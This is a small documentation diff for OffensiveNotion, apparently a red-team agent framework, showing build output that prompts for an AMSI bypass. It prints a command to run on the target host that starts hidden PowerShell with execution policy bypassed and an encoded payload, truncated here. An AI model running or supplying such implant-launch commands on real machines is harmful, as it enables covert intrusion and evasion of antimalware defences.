@@ -34,7 +34,7 @@ husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -o windows -b relea
 ...[snip]...
 [*] Copying agent
 [*] Generating payload
-[!] Enter your favorite AMSI bypass. Leave blank for a default > [...enter or leave blank]
+[!] Enter your favorite AMSI bypass. Leave blank for a default > [...enter or leave blank...]
 
 [!] Run this on the target host:
 [*] powershell.exe -nop -w hidden -ep bypass -e JABRAGYAbAB0AEcATQBmAGkAPQAkAG4AdQBsAGwAOwAkAGcAdAB......
